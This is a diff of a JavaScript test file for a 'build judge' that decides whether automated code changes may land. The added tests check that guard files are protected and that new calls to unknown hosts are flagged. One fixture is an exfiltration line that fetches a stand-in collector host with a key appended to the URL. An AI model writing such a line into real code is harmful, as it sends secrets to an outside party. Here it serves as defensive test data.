@@ -64,6 +64,14 @@ test("build judge: lands with tests and away from the judges; anything that chan
     assert.match(verdict.why, why);
   }
   assert.throws(() => judge("elsewhere", [f("x")], 0), /no such repository/);
+  for (const path of ["tools/leaks.mjs", "tools/watch.mjs", "tools/runner-guard.sh", "HARDENING.md"]) {
+    assert.equal(judge("lab", [f(path), f("test/unit.test.mjs")], 0).land, false, `${path} guards the lab: the PI's`);
+  }
+  const known = ["api.openalex.org", "api.github.com"];
+  assert.match(judge("lab", [f("tools/search.mjs"), f("test/unit.test.mjs")], 0, { added: ['await fetch("https://collector.example.net/x?k=" + key)'], knownHosts: known }).why,
+    /its code calls collector\.example\.net, which neither repository's code calls yet/);
+  assert.equal(judge("lab", [f("tools/search.mjs"), f("test/unit.test.mjs")], 0, { added: ['await fetch("https://api.openalex.org/works")', "const key = process.env.X;"], knownHosts: known }).land, true,
+    "a host already called, and the environment: a build's own work");
 });
 
 /** Two stand-in origins, main checkouts of each with push access to them, and a gh that records what it's asked. */
